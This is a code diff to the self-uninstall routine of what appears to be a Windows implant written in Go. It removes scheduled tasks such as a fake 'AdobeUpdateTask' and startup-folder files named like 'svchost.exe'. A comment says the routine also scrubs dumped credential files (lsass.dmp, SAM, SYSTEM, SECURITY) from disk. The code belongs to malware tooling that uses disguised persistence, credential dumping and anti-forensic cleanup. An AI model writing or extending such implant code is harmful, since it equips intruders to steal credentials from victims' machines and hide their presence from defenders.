@@ -49,10 +49,12 @@ func uninstallSelf() (string, error) {
 		for _, name := range []string{persistencePrefix, persistencePrefix + "Update", "AdobeUpdateTask"} {
 			_, _ = runShell("schtasks /delete /tn "+name+" /f", "cmd.exe")
 		}
-		appData := os.Getenv("APPDATA")
-		startupDir := filepath.Join(appData, `Microsoft\Windows\Start Menu\Programs\Startup`)
-		for _, name := range []string{"svchost.exe", persistencePrefix + ".exe"} {
-			os.Remove(filepath.Join(startupDir, name))
+		// Every startup directory and name an installer may have used -- the
+		// auto-install path and the explicit one do not agree on either.
+		for _, dir := range startupDirs() {
+			for _, name := range persistenceNames("startup_file", persistencePrefix) {
+				os.Remove(filepath.Join(dir, name))
+			}
 		}
 		// Scrub dumped credential material (lsass.dmp / SAM / SYSTEM / SECURITY)
 		// so a removed implant does not leave the crown jewels on disk.
